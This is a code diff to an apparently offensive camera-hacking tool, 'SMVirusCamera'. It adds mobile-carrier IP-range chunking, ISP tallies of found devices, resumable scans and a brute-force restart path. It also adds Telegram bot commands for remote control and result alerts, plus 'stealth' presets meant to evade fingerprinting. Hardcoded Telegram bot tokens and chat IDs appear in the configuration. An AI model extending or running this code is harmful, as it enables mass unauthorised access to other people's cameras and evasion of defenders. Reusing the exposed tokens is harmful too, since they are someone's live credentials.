-def show_random_fact() -> None:
+def show_random_fact(count: int = 3) -> None:
+    """Display `count` random cyber facts automatically — no keypress required."""
+    import random as _r2
     C, Y, W = Fore.CYAN, Fore.YELLOW, Style.RESET_ALL
-    print(f"\n{C}{'─'*62}{W}")
-    print(f"  {Y}💡 Cyber Fact:{W} {random_cyber_fact()}")
-    print(f"{C}{'─'*62}{W}\n")
+    chosen = _r2.sample(_CYBER_FACTS, min(count, len(_CYBER_FACTS)))
+    print(f"\n{C}{'─'*66}{W}")
+    for i, fact in enumerate(chosen, 1):
+        print(f"  {Y}💡 Fact #{i}:{W} {fact}")
+    print(f"{C}{'─'*66}{W}\n")
 
 # ── Scan Mood Indicator ───────────────────────────────────────────────────────
 _MOODS = [
@@ -2332,7 +2671,8 @@ def _inject_preferred_admin(ip: str, port: int, username: str, password: str,
 
 # ── 4G/5G Modem Camera Finder ─────────────────────────────────────────────────
 _MOBILE_CARRIER_CIDRS: dict = {
-    'BD': ['117.18.0.0/16','103.15.250.0/24','45.125.56.0/22','202.134.8.0/21'],
+    'BD': ['117.18.0.0/16','103.15.250.0/24','45.125.56.0/22','202.134.8.0/21',
+           '111.119.0.0/16','58.97.128.0/17','103.102.92.0/22'],  # merged duplicates
     'IN': ['49.32.0.0/11','49.36.0.0/14','103.17.68.0/22','117.200.0.0/13'],
     'PK': ['111.68.96.0/19','103.7.56.0/22','202.163.96.0/19','36.255.0.0/16'],
     'ID': ['114.122.0.0/15','180.240.0.0/14','103.28.12.0/22','116.206.0.0/15'],
@@ -2351,8 +2691,42 @@ _MOBILE_CARRIER_CIDRS: dict = {
     'UA': ['91.197.68.0/22','37.57.0.0/16','46.150.0.0/16','176.38.0.0/16'],
     'RU': ['46.0.0.0/11','92.101.0.0/17','176.214.0.0/15','37.144.0.0/13'],
     'TR': ['78.161.0.0/17','77.79.0.0/16','85.104.0.0/14','94.55.0.0/16'],
-    'BD': ['111.119.0.0/16','58.97.128.0/17','103.102.92.0/22'],
 }
+
+def _cidr_to_chunks(cidr_str: str, chunk_size: int = 65536) -> list:
+    """
+    Split a CIDR block into scan-sized (chunk_size) IP ranges.
+    Returns list of (start_ip, end_ip, chunk_num, total_chunks) tuples.
+    Uses integer arithmetic — never expands the full host list into memory.
+    This avoids the 65537-cap problem in ip_range_to_list for large CIDRs.
+    """
+    try:
+        import ipaddress as _ipm2
+        _net = _ipm2.IPv4Network(cidr_str, strict=False)
+        _first = int(_net.network_address) + 1   # skip network address
+        _last  = int(_net.broadcast_address) - 1  # skip broadcast
+        if _first > _last:
+            return []
+        _total = _last - _first + 1
+        _total_chunks = (_total + chunk_size - 1) // chunk_size
+        _chunks = []
+        _cur = _first
+        _cn  = 1
+        while _cur <= _last:
+            _end = min(_cur + chunk_size - 1, _last)
+            _chunks.append((
+                str(_ipm2.IPv4Address(_cur)),
+                str(_ipm2.IPv4Address(_end)),
+                _cn,
+                _total_chunks
+            ))
+            _cur = _end + 1
+            _cn += 1
+        return _chunks
+    except Exception as _ce:
+        print(f"{Fore.RED}[!] _cidr_to_chunks error for {cidr_str}: {_ce}{Style.RESET_ALL}")
+        return []
+
 
 def list_mobile_camera_targets(country_code: str = '') -> list:
     """
@@ -2390,14 +2764,85 @@ def record_isp(isp: str) -> None:
         return
     with _isp_tracker_lock:
         _ISP_TRACKER[isp] = _ISP_TRACKER.get(isp, 0) + 1
+    # Persist every 50 new sightings to avoid losing data on crash
+    if _ISP_TRACKER.get(isp, 0) % 50 == 1:
+        try:
+            with open(_ISP_TRACKER_FILE, 'w', encoding='utf-8') as _f:
+                json.dump(_ISP_TRACKER, _f)
+        except Exception:
+            pass
+
+_ISP_TRACKER_FILE = os.path.join(SCRIPT_DIR, 'isp_tracker.json')
+
+def _save_isp_tracker() -> None:
+    """Persist _ISP_TRACKER to disk."""
+    try:
+        with open(_ISP_TRACKER_FILE, 'w', encoding='utf-8') as _f:
+            json.dump(_ISP_TRACKER, _f)
+    except Exception:
+        pass
+
+def _load_isp_tracker() -> None:
+    """Load _ISP_TRACKER from disk on startup."""
+    global _ISP_TRACKER
+    try:
+        if os.path.exists(_ISP_TRACKER_FILE):
+            with open(_ISP_TRACKER_FILE, 'r', encoding='utf-8') as _f:
+                _ISP_TRACKER.update(json.load(_f))
+    except Exception:
+        pass
+
+def _build_isp_report_from_files() -> dict:
+    """Build ISP counts by doing geo lookups on IPs from ValidCamera files."""
+    tracker: dict = {}
+    for fp in find_valid_camera_files():
+        try:
+            with open(fp, 'r', encoding='utf-8', errors='replace') as _f:
+                for line in _f:
+                    if line.startswith('IP:'):
+                        ip = line.split(':', 1)[1].strip().split(':')[0]
+                        geo = get_geographic_location(ip)
+                        if geo:
+                            isp = geo.get('isp') or geo.get('org') or ''
+                            if isp:
+                                tracker[isp] = tracker.get(isp, 0) + 1
+        except Exception:
+            pass
+    return tracker
 
 def isp_diversity_report() -> None:
     """Display distribution of found devices across ISPs."""
-    C, G, Y, W = Fore.CYAN, Fore.GREEN, Fore.YELLOW, Style.RESET_ALL
-    if not _ISP_TRACKER:
-        print(f"{Y}[!] No ISP data recorded yet — start a scan first.{W}")
-        return
-    ranked = sorted(_ISP_TRACKER.items(), key=lambda x: x[1], reverse=True)
+    C, G, Y, W, Y2 = Fore.CYAN, Fore.GREEN, Fore.YELLOW, Style.RESET_ALL, Fore.YELLOW
+    tracker = dict(_ISP_TRACKER)
+    if not tracker:
+        # Try loading from disk
+        _load_isp_tracker()
+        tracker = dict(_ISP_TRACKER)
+    if not tracker:
+        # Offer to build from ValidCamera files
+        files = find_valid_camera_files()
+        if not files:
+            print(f"{Y}[!] No ISP data and no ValidCamera files found.{W}")
+            print(f"  {C}→ Start a scan first to collect ISP data automatically.{W}")
+            return
+        print(f"\n{Y}[!] No live ISP data recorded yet.{W}")
+        print(f"  {C}ISP data is collected automatically during scans (geo lookups).{W}")
+        print(f"  {C}Option: build report from {len(files)} saved ValidCamera file(s) now?{W}")
+        print(f"  {Y}Note: this makes geo API calls for each saved IP — may be slow.{W}")
+        _ch = input(f"{G}Build from saved files? [y/N]: {W}").strip().lower()
+        if _ch != 'y':
+            print(f"  {C}→ Start any scan to populate ISP data automatically next time.{W}")
+            return
+        print(f"{C}[→] Looking up ISP data from saved cameras...{W}")
+        tracker = _build_isp_report_from_files()
+        if tracker:
+            with _isp_tracker_lock:
+                _ISP_TRACKER.update(tracker)
+            _save_isp_tracker()
+        if not tracker:
+            print(f"{Y}[!] No ISP data found in ValidCamera files.{W}")
+            return
+    ranked = sorted(tracker.items(), key=lambda x: x[1], reverse=True)
     total  = sum(v for _, v in ranked)
     print(f"\n{C}{'═'*62}{W}")
     print(f"{G}  ISP Diversity Report — {len(ranked)} ISPs, {total} devices{W}")
@@ -2670,29 +3115,12 @@ def write_system_log(entry: str):
 
 # Telegram Configuration
 TELEGRAM_CONFIG = {
-                      "enabled": true,
-                      "send_realtime": true,
-                      "send_summary": true,
-                      "destinations": [
-                        {
-                          "name": "Bot 1 - Main Chat",
-                          "bot_token": "6507503422:AAGq0dg7s8B7B3KifGWfOZocu0fScXEUp48",
-                          "chat_id": "568235637",
-                          "enabled": true
-                        },
-                        {
-                          "name": "Bot 2 - Channel/Private",
-                          "bot_token": "6507503422:AAGq0dg7s8B7B3KifGWfOZocu0fScXEUp48",
-                          "chat_id": "-1003757607806",
-                          "enabled": true
-                        },
-                        {
-                          "name": "Bot 3 - Backup Bot",
-                          "bot_token": "8684626968:AAFujEXXnwubxJ5tqvmQA8yE8u6IudpZf54",
-                          "chat_id": "7988300610",
-                          "enabled": true
-                        }
-  ]
+    "bot_token": "6507503422:AAGq0dg7s8B7B3KifGWfOZocu0fScXEUp48",
+    "chat_id": "568235637",
+    "enabled": True,
+    "send_realtime": True,
+    "send_summary": True
+}
 
 def load_telegram_config():
     """Load Telegram configuration from file or environment variables"""
@@ -2947,11 +3375,12 @@ def _telegram_worker():
     min_interval_message = 0.5
     min_interval_photo   = 3.0
     # ── Pool health watchdog ───────────────────────────────────────────────────
-    # Count consecutive tasks where every destination send failed.  After 5 in
+    # Count consecutive tasks where every destination send failed.  After N in
     # a row we force a full session reset so a persistently exhausted pool never
-    # silently blocks alerts forever.
+    # silently blocks alerts forever.  Threshold is read from CLI arg
+    # --tg-fail-threshold (default 5).
     _consec_fails = 0
-    _CONSEC_FAIL_THRESHOLD = 5
+    _CONSEC_FAIL_THRESHOLD = int(getattr(_CLI_ARGS, 'tg_fail_threshold', None) or 5)
     while True:
         try:
             task = telegram_queue.get(timeout=2)
@@ -3560,7 +3989,40 @@ def _telegram_cmd_worker(bot_token: str) -> None:
                 reply_token = bot_token
                 cmd = text.split()[0].lower() if text.startswith("/") else ""
 
-                if cmd in ("/status", f"/status@{bot_token.split(':')[0]}"):
+                if cmd in ("/ping", f"/ping@{bot_token.split(':')[0]}"):
+                    _telegram_cmd_reply(
+                        reply_token, from_chat,
+                        "🏓 <b>Pong!</b>\n"
+                        f"━━━━━━━━━━━━━━━━━━━━━━\n"
+                        f"✅ Bot is alive and listening.\n"
+                        f"🕒 {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}"
+                    )
+
+                elif cmd in ("/uptime", f"/uptime@{bot_token.split(':')[0]}"):
+                    _elapsed   = time.time() - start_time
+                    _days      = int(_elapsed // 86400)
+                    _hours     = int((_elapsed % 86400) // 3600)
+                    _mins      = int((_elapsed % 3600) // 60)
+                    _secs      = int(_elapsed % 60)
+                    if _days:
+                        _up_str = f"{_days}d {_hours}h {_mins}m {_secs}s"
+                    elif _hours:
+                        _up_str = f"{_hours}h {_mins}m {_secs}s"
+                    else:
+                        _up_str = f"{_mins}m {_secs}s"
+                    _launched  = datetime.fromtimestamp(start_time).strftime('%Y-%m-%d %H:%M:%S')
+                    _thr_count = threading.active_count()
+                    _telegram_cmd_reply(
+                        reply_token, from_chat,
+                        f"⏱ <b>Server Uptime</b>\n"
+                        f"━━━━━━━━━━━━━━━━━━━━━━\n"
+                        f"🟢 Running for: <b>{_up_str}</b>\n"
+                        f"🚀 Started at: {_launched}\n"
+                        f"🧵 Active threads: {_thr_count}\n"
+                        f"🕒 {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}"
+                    )
+
+                elif cmd in ("/status", f"/status@{bot_token.split(':')[0]}"):
                     _telegram_cmd_reply(reply_token, from_chat, _build_status_message())
 
                 elif cmd in ("/list", "/files",
@@ -3882,41 +4344,83 @@ def _telegram_cmd_worker(bot_token: str) -> None:
                             _done  = _sp.get('scanned_count', 0)
                             _total = _sp.get('total_ips', 0)
                             _pct   = int(_done * 100 / _total) if _total else 0
-                            _resume_country = next(
-                                (c for c in COUNTRIES.values()
-                                 if c.get('code') == _rc), None
-                            )
-                            if _resume_country:
-                                def _run_scan(_c=_resume_country):
-                                    try:
-                                        scan_country_cameras_detection_only(_c)
-                                    except Exception as _e:
-                                        _log_tg_err(f"[/restart] IP scan error: {_e}")
-                                threading.Thread(
-                                    target=_run_scan, daemon=True,
-                                    name="RestartedIPScan"
-                                ).start()
-                                _also = ""
-                                if _bp:
-                                    _bf = os.path.basename(_bp.get('input_file', '?'))
-                                    _also = (f"\n📌 Login-check progress for <code>{_bf}</code> "
-                                             f"is also saved — send /restart again after this scan.")
-                                _telegram_cmd_reply(
-                                    reply_token, from_chat,
-                                    f"🔄 <b>IP Scan Restarted</b>\n"
-                                    f"━━━━━━━━━━━━━━━━━━━━━━\n"
-                                    f"🌍 Country: <b>{_rn} ({_rc})</b>\n"
-                                    f"📍 Resuming: {_done:,}/{_total:,} IPs ({_pct}%)\n"
-                                    f"🕒 {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}"
-                                    + _also
-                                )
+                            # ── IP-range scans store "start-end" as country_code ──
+                            _rc_is_ip_range_tg = ('.' in _rc and '-' in _rc)
+                            if _rc_is_ip_range_tg:
+                                # Resume as a direct IP-range scan
+                                try:
+                                    _ip_dash_tg = _rc.rfind('-')
+                                    _rip_start_tg = _rc[:_ip_dash_tg]
+                                    _rip_end_tg   = _rc[_ip_dash_tg+1:]
+                                    def _run_ip_range_scan(_s=_rip_start_tg, _e=_rip_end_tg):
+                                        try:
+                                            clear_scan_progress()
+                                            _cr = _merge_4g_creds(load_credentials())
+                                            scan_ip_range(_s, _e, _cr)
+                                        except Exception as _err:
+                                            _log_tg_err(f"[/restart] IP range scan error: {_err}")
+                                    threading.Thread(
+                                        target=_run_ip_range_scan, daemon=True,
+                                        name="RestartedIPRangeScan"
+                                    ).start()
+                                    _also = ""
+                                    if _bp:
+                                        _bf = os.path.basename(_bp.get('input_file', '?'))
+                                        _also = (f"\n📌 Login-check for <code>{_bf}</code> "
+                                                 f"also saved — send /restart again after this scan.")
+                                    _telegram_cmd_reply(
+                                        reply_token, from_chat,
+                                        f"🔄 <b>IP Range Scan Restarted</b>\n"
+                                        f"━━━━━━━━━━━━━━━━━━━━━━\n"
+                                        f"📡 Range: <code>{_rip_start_tg} – {_rip_end_tg}</code>\n"
+                                        f"📍 Was at: {_done:,}/{_total:,} IPs ({_pct}%)\n"
+                                        f"🔁 Restarting from beginning (already-found cams skipped)\n"
+                                        f"🕒 {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}"
+                                        + _also
+                                    )
+                                except Exception as _tg_rip_err:
+                                    _telegram_cmd_reply(
+                                        reply_token, from_chat,
+                                        f"❌ Could not parse range <b>{_rc}</b>: {_tg_rip_err}\n"
+                                        f"Clearing stale progress."
+                                    )
+                                    clear_scan_progress()
                             else:
-                                _telegram_cmd_reply(
-                                    reply_token, from_chat,
-                                    f"❌ Country code <b>{_rc}</b> not found in database.\n"
-                                    f"Clearing stale progress — start a fresh scan from the terminal."
+                                _resume_country = next(
+                                    (c for c in COUNTRIES.values()
+                                     if c.get('code') == _rc), None
                                 )
-                                clear_scan_progress()
+                                if _resume_country:
+                                    def _run_scan(_c=_resume_country):
+                                        try:
+                                            scan_country_cameras_detection_only(_c)
+                                        except Exception as _e:
+                                            _log_tg_err(f"[/restart] IP scan error: {_e}")
+                                    threading.Thread(
+                                        target=_run_scan, daemon=True,
+                                        name="RestartedIPScan"
+                                    ).start()
+                                    _also = ""
+                                    if _bp:
+                                        _bf = os.path.basename(_bp.get('input_file', '?'))
+                                        _also = (f"\n📌 Login-check progress for <code>{_bf}</code> "
+                                                 f"is also saved — send /restart again after this scan.")
+                                    _telegram_cmd_reply(
+                                        reply_token, from_chat,
+                                        f"🔄 <b>IP Scan Restarted</b>\n"
+                                        f"━━━━━━━━━━━━━━━━━━━━━━\n"
+                                        f"🌍 Country: <b>{_rn} ({_rc})</b>\n"
+                                        f"📍 Resuming: {_done:,}/{_total:,} IPs ({_pct}%)\n"
+                                        f"🕒 {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}"
+                                        + _also
+                                    )
+                                else:
+                                    _telegram_cmd_reply(
+                                        reply_token, from_chat,
+                                        f"❌ Country code <b>{_rc}</b> not found in database.\n"
+                                        f"Clearing stale progress — start a fresh scan from the terminal."
+                                    )
+                                    clear_scan_progress()
 
                         else:  # brute-force restart
                             _bf_path  = _bp.get('input_file', '')
@@ -4036,6 +4540,8 @@ def _telegram_cmd_worker(bot_token: str) -> None:
                     help_text = (
                         "🤖 <b>SMVirusCamera Bot Commands</b>\n"
                         "━━━━━━━━━━━━━━━━━━━━━━\n"
+                        "/ping            — Check if bot is alive\n"
+                        "/uptime          — How long the server has been running\n"
                         "/status          — Live scan progress\n"
                         "                   mode · country · % · speed · ETA\n"
                         "/scan &lt;CC&gt;       — Start scan for country code\n"
@@ -4724,8 +5230,11 @@ def get_system_stats_str() -> str:
 def get_adaptive_max_workers(base_workers: int) -> int:
     """Return the thread count to use, respecting (in priority order):
       1. Remote override set by /threads <n> bot command
-      2. System-pressure reduction (psutil RAM/CPU checks)
-      3. base_workers unchanged
+      2. RAM pressure reduction  (RAM OOM is fatal — always protect)
+      3. CPU spike reduction     (only reduce on UNSTABLE spikes, not stable high CPU)
+         High + stable CPU = good: threads are doing real work.
+         High + spiking CPU = bad: system becoming unresponsive.
+      4. base_workers unchanged  (default — use full capacity)
     """
     # 1 ─ Remote override from /threads bot command
     with _remote_thread_override_lock:
@@ -4733,44 +5242,69 @@ def get_adaptive_max_workers(base_workers: int) -> int:
     if override > 0:
         return override
 
-    # 2 ─ Adaptive psutil-based reduction
+    # 2 ─ Adaptive psutil-based reduction (RAM + CPU spike detection)
     try:
         import psutil as _ps
+
         mem = _ps.virtual_memory()
-        cpu = _ps.cpu_percent(interval=0.1)
-        if mem.percent > 90 or cpu > 96:
+
+        # ── RAM pressure: always protect — OOM kills the process ──────────────
+        if mem.percent > 92:
             reduced = max(4, base_workers // 4)
-            _msg = (f"⚠️ <b>Thread Count Reduced (Severe Pressure)</b>\n"
-                    f"RAM: {mem.percent:.0f}% | CPU: {cpu:.0f}%\n"
+            _msg = (f"⚠️ <b>Thread Count Reduced (Critical RAM)</b>\n"
+                    f"RAM: {mem.percent:.0f}%\n"
                     f"Threads: {base_workers} → {reduced}")
-            print(f"\n{Fore.YELLOW}[!] System under pressure "
-                  f"(RAM {mem.percent:.0f}% / CPU {cpu:.0f}%) "
+            print(f"\n{Fore.RED}[!] Critical RAM ({mem.percent:.0f}%) "
                   f"— threads {base_workers} → {reduced}{Style.RESET_ALL}")
             _now = time.time()
             if (TELEGRAM_CONFIG.get("enabled") and
                     _now - _get_adaptive_last_tg.get('t', 0) > 60):
                 _get_adaptive_last_tg['t'] = _now
-                try:
-                    send_telegram_message(_msg)
-                except Exception:
-                    pass
+                try: send_telegram_message(_msg)
+                except Exception: pass
             return reduced
-        if mem.percent > 80:
+
+        if mem.percent > 87:
             reduced = max(8, base_workers // 2)
             _msg = (f"⚠️ <b>Thread Count Reduced (High RAM)</b>\n"
                     f"RAM: {mem.percent:.0f}%\n"
                     f"Threads: {base_workers} → {reduced}")
-            print(f"\n{Fore.YELLOW}[!] High RAM usage ({mem.percent:.0f}%) "
+            print(f"\n{Fore.YELLOW}[!] High RAM ({mem.percent:.0f}%) "
                   f"— threads {base_workers} → {reduced}{Style.RESET_ALL}")
             _now = time.time()
             if (TELEGRAM_CONFIG.get("enabled") and
                     _now - _get_adaptive_last_tg.get('t', 0) > 60):
                 _get_adaptive_last_tg['t'] = _now
-                try:
-                    send_telegram_message(_msg)
-                except Exception:
-                    pass
+                try: send_telegram_message(_msg)
+                except Exception: pass
             return reduced
+
+        # ── CPU spike detection: 3 samples over 0.6 s ─────────────────────────
+        # High + STABLE CPU (e.g. sustained 85–95%) = threads are doing real work.
+        # High + SPIKING CPU (all 3 samples > 98%) = system struggling → step down.
+        _cpu_samples = [_ps.cpu_percent(interval=0.2) for _ in range(3)]
+        _cpu_max  = max(_cpu_samples)
+        _cpu_min  = min(_cpu_samples)
+        _cpu_mean = sum(_cpu_samples) / 3
+        _cpu_spike = _cpu_max > 98 and _cpu_min > 95  # all samples pinned at ceiling
+
+        if _cpu_spike:
+            reduced = max(6, int(base_workers * 0.70))   # gentle 30% step-down
+            _msg = (f"⚠️ <b>Thread Count Reduced (CPU Spike)</b>\n"
+                    f"CPU: {_cpu_mean:.0f}% (min {_cpu_min:.0f}% / max {_cpu_max:.0f}%)\n"
+                    f"Threads: {base_workers} → {reduced}")
+            print(f"\n{Fore.YELLOW}[!] CPU spike detected "
+                  f"({_cpu_min:.0f}%–{_cpu_max:.0f}%) "
+                  f"— threads {base_workers} → {reduced}{Style.RESET_ALL}")
+            _now = time.time()
+            if (TELEGRAM_CONFIG.get("enabled") and
+                    _now - _get_adaptive_last_tg.get('t', 0) > 60):
+                _get_adaptive_last_tg['t'] = _now
+                try: send_telegram_message(_msg)
+                except Exception: pass
+            return reduced
+
+        # High but stable CPU — leave threads alone, this is the desired state
     except ImportError:
         pass
     return base_workers
@@ -4851,23 +5385,27 @@ def get_scan_error_rate() -> float:
 
 def check_error_rate_and_cooldown(
     current_workers: int,
-    threshold: float  = 0.80,
-    cooldown_sec: int = 30,
+    threshold: float  = 0.97,
+    cooldown_sec: int = 15,
     min_workers: int  = 4,
 ) -> int:
-    """If the rolling error rate ≥ threshold, pause for cooldown_sec seconds,
-    halve the thread count, then clear the window and resume.
-    Returns the (possibly reduced) worker count.
+    """If the rolling network-failure rate ≥ threshold, do a short cooldown and
+    return to the SAME thread count (no reduction).  Thread count is only reduced
+    by get_adaptive_max_workers() based on real system pressure (RAM / CPU spike).
 
-    The cooldown prevents hammering a network that is already failing and gives
-    firewalls / rate-limiters time to reset before the scan continues.
+    Threshold is intentionally high (default 97%) because broad IP scanning
+    produces naturally high 'error' rates — most IPs have no camera.  The cooldown
+    fires only when essentially every single attempt is failing, which signals a
+    genuine network-level block (firewall, rate-limit, or ISP null-route).
+
     Sends a Telegram alert both when the cooldown starts and when it ends."""
     rate = get_scan_error_rate()
     if rate >= threshold:
-        reduced = max(min_workers, current_workers // 2)
+        # No thread reduction — keep workers the same, just pause briefly
+        reduced = current_workers
         print(
-            f"\n{Fore.YELLOW}[!] Thread error rate {rate*100:.0f}% ≥ {threshold*100:.0f}%"
-            f" — cooling down {cooldown_sec}s, then threads {current_workers} → {reduced}"
+            f"\n{Fore.YELLOW}[!] Network failure rate {rate*100:.0f}% ≥ {threshold*100:.0f}%"
+            f" — possible rate-limit/block, cooling down {cooldown_sec}s (threads unchanged: {current_workers})"
             f"{Style.RESET_ALL}"
         )
 
@@ -4938,7 +5476,7 @@ def ip_range_to_list(start_ip: str, end_ip: str) -> List[str]:
         while current <= end:
             ip_list.append(str(current))
             current += 1
-            if len(ip_list) > 65536:  # Safety limit
+            if len(ip_list) >= 65536:  # Safety limit — cap at exactly 65536, not 65537
                 break
 
         return ip_list
@@ -6986,6 +7524,17 @@ def scan_ip_range(start_ip: str,
     mascot_react('scanning', f"Scanning {total_ips} IPs with {max_workers} threads...")
     start_scan_dashboard(15)
 
+    # ── Background progress saver (saves every 30 s so scan can be resumed) ──
+    _ir_range_label = f"{start_ip}-{end_ip}"
+    _bg_saver_stop.clear()
+    _ir_bg_saver_t = threading.Thread(
+        target=_bg_progress_saver,
+        args=(_ir_range_label, f"IP Range {_ir_range_label}", total_ips,
+              os.path.join(SCRIPT_DIR, 'range_scan_found.txt')),
+        daemon=True
+    )
+    _ir_bg_saver_t.start()
+
     # ── Background progress-ticker thread ────────────────────────────────────
     # Prints the ⚡ line every 2 s so the bar stays live even when all worker
     # threads are blocked waiting for network timeouts (can be 40+ s each).
@@ -7067,8 +7616,9 @@ def scan_ip_range(start_ip: str,
                 with results_lock:
                     scanned_count += 1
 
-    # Stop the background progress ticker before printing final stats
+    # Stop the background progress ticker and progress saver before finishing
     _ir_tick_ev.set()
+    _bg_saver_stop.set()
     print()  # move past the \r progress line
 
     stop_scan_dashboard()
@@ -8075,7 +8625,12 @@ def get_geographic_location(ip: str) -> dict:
                 location_info['region'] = data.get('regionName', 'Unknown')
                 location_info['city'] = data.get('city', 'Unknown')
                 location_info['postal_code'] = data.get('zip', 'Unknown')
+                location_info['isp'] = data.get('isp', '')
+                location_info['org'] = data.get('org', '')
                 if location_info['country'] != 'Unknown':
+                    _isp_val = data.get('isp') or data.get('org') or ''
+                    if _isp_val:
+                        record_isp(_isp_val)
                     with _geo_cache_lock:
                         _geo_cache[ip] = location_info
                     return location_info
@@ -13023,6 +13578,7 @@ def download_device_config(ip: str, port: int, username: str, password: str,
 def city_level_grouping(file_path: str = None) -> None:
     """Parse a ValidCamera file and rank cities by exposed device count."""
     C, G, Y, W = Fore.CYAN, Fore.GREEN, Fore.YELLOW, Style.RESET_ALL
+    selected_files = []
     if not file_path:
         files = find_valid_camera_files()
         if not files:
@@ -13031,25 +13587,34 @@ def city_level_grouping(file_path: str = None) -> None:
         print(f"\n{C}Select file for city grouping:{W}")
         for i, f in enumerate(files, 1):
             print(f"  {Y}{i}.{W} {os.path.basename(f)}")
+        print(f"  {Y}a.{W} ALL files combined")
         try:
-            ch = input(f"{G}Choice: {W}").strip()
-            idx = int(ch) - 1
-            file_path = files[idx]
+            ch = input(f"{G}Choice: {W}").strip().lower()
+            if ch == 'a':
+                selected_files = files
+            else:
+                idx = int(ch) - 1
+                selected_files = [files[idx]]
         except Exception:
             return
+    else:
+        selected_files = [file_path]
     cities: dict = {}
-    try:
-        with open(file_path, 'r', encoding='utf-8', errors='replace') as _f:
-            for line in _f:
-                if line.startswith('City:'):
-                    city = line.split(':', 1)[1].strip()
-                    cities[city] = cities.get(city, 0) + 1
-    except Exception as e:
-        print(f"{Y}[!] Error reading file: {e}{W}")
+    for fp in selected_files:
+        try:
+            with open(fp, 'r', encoding='utf-8', errors='replace') as _f:
+                for line in _f:
+                    if line.startswith('City:'):
+                        city = line.split(':', 1)[1].strip()
+                        cities[city] = cities.get(city, 0) + 1
+        except Exception as e:
+            print(f"{Y}[!] Error reading {os.path.basename(fp)}: {e}{W}")
+    if not cities:
         return
+    label = "ALL files" if len(selected_files) > 1 else os.path.basename(selected_files[0])
     ranked = sorted(cities.items(), key=lambda x: x[1], reverse=True)
     print(f"\n{C}{'═'*50}{W}")
-    print(f"{G}  City Rankings — {os.path.basename(file_path)}{W}")
+    print(f"{G}  City Rankings — {label}{W}")
     print(f"{C}{'═'*50}{W}")
     for rank, (city, count) in enumerate(ranked[:30], 1):
         bar = '█' * min(count, 40)
@@ -13063,35 +13628,45 @@ def result_diff_viewer() -> None:
     if len(files) < 2:
         print(f"{Y}[!] Need at least 2 ValidCamera files to compare.{W}")
         return
-    print(f"\n{C}Select File A (older):{W}")
-    for i, f in enumerate(files, 1):
-        print(f"  {Y}{i}.{W} {os.path.basename(f)}")
+
+    def _extract_ips(path_or_list):
+        ips = set()
+        paths = path_or_list if isinstance(path_or_list, list) else [path_or_list]
+        for path in paths:
+            try:
+                with open(path, 'r', encoding='utf-8', errors='replace') as _f:
+                    for line in _f:
+                        if line.startswith('IP:'):
+                            ips.add(line.split(':', 1)[1].strip())
+            except Exception:
+                pass
+        return ips
+
+    def _pick_file(label, files):
+        print(f"\n{C}Select {label}:{W}")
+        for i, f in enumerate(files, 1):
+            print(f"  {Y}{i}.{W} {os.path.basename(f)}")
+        print(f"  {Y}a.{W} ALL files combined")
+        ch = input(f"{G}{label}: {W}").strip().lower()
+        if ch == 'a':
+            return files, "ALL files"
+        idx = int(ch) - 1
+        return [files[idx]], os.path.basename(files[idx])
+
     try:
-        a_idx = int(input(f"{G}File A: {W}").strip()) - 1
-        b_idx = int(input(f"{G}File B: {W}").strip()) - 1
-        fa, fb = files[a_idx], files[b_idx]
+        files_a, label_a = _pick_file("File A (older)", files)
+        files_b, label_b = _pick_file("File B (newer)", files)
     except Exception:
         return
 
-    def _extract_ips(path):
-        ips = set()
-        try:
-            with open(path, 'r', encoding='utf-8', errors='replace') as _f:
-                for line in _f:
-                    if line.startswith('IP:'):
-                        ips.add(line.split(':', 1)[1].strip())
-        except Exception:
-            pass
-        return ips
-
-    ips_a = _extract_ips(fa)
-    ips_b = _extract_ips(fb)
+    ips_a = _extract_ips(files_a)
+    ips_b = _extract_ips(files_b)
     new_ips  = ips_b - ips_a
     gone_ips = ips_a - ips_b
     same_ips = ips_a & ips_b
     print(f"\n{C}{'═'*50}{W}")
-    print(f"  A: {os.path.basename(fa)}  ({len(ips_a)} IPs)")
-    print(f"  B: {os.path.basename(fb)}  ({len(ips_b)} IPs)")
+    print(f"  A: {label_a}  ({len(ips_a)} IPs)")
+    print(f"  B: {label_b}  ({len(ips_b)} IPs)")
     print(f"{C}{'─'*50}{W}")
     print(f"  {G}New  (in B not A):{W} {len(new_ips)}")
     for ip in sorted(new_ips)[:20]:
@@ -15358,23 +15933,55 @@ def show_repeat_offenders() -> None:
 
 
 def toggle_stealth_mode() -> None:
-    """Toggle the anti-detection stealth mode on or off."""
-    global _stealth_mode, _STEALTH_MIN, _STEALTH_MAX
+    """Toggle anti-detection stealth mode with Low / Medium / High / Custom presets.
+    Any change is immediately saved to stealth_config.json and restored on next run."""
+    global _stealth_mode, _STEALTH_MIN, _STEALTH_MAX, _STEALTH_PRESET_NAME
     G, Y, W, C = Fore.GREEN, Fore.YELLOW, Style.RESET_ALL, Fore.CYAN
+
     _stealth_mode = not _stealth_mode
     if _stealth_mode:
-        print(f"\n{G}[✓] Stealth Mode ON{W} — random delays {_STEALTH_MIN:.2f}s–{_STEALTH_MAX:.2f}s, "
-              f"UA rotation, proxy rotation all active.")
+        # ── Preset selector ────────────────────────────────────────────────────
+        _STEALTH_PRESETS = {
+            '1': ('Low',    0.05, 0.20,  "Fast scan — minimal jitter, light fingerprint evasion"),
+            '2': ('Medium', 0.20, 0.60,  "Balanced — mimics slow human browsing patterns"),
+            '3': ('High',   0.80, 2.50,  "Paranoid — long random gaps, very hard to fingerprint"),
+            '4': ('Custom', None, None,  "Enter your own min/max delay values"),
+        }
+        print(f"\n{G}[✓] Stealth Mode{W} — choose a delay preset:\n")
+        for k, (pname, mn, mx, desc) in _STEALTH_PRESETS.items():
+            cur = f" {C}← current{W}" if pname == _STEALTH_PRESET_NAME else ""
+            if mn is not None:
+                print(f"  {C}[{k}]{W} {pname:<8}  {G}{mn:.2f}s – {mx:.2f}s{W}  {desc}{cur}")
+            else:
+                print(f"  {C}[{k}]{W} {pname:<8}  {desc}{cur}")
+        print()
         try:
-            _mn = float(input(f"{G}  Min delay (s) [{_STEALTH_MIN}]: {W}").strip() or _STEALTH_MIN)
-            _mx = float(input(f"{G}  Max delay (s) [{_STEALTH_MAX}]: {W}").strip() or _STEALTH_MAX)
-            _STEALTH_MIN = max(0.0, _mn)
-            _STEALTH_MAX = max(_STEALTH_MIN, _mx)
+            choice = input(f"  Select preset {C}[1-4]{W} (default=2 Medium): ").strip() or '2'
+            if choice in _STEALTH_PRESETS:
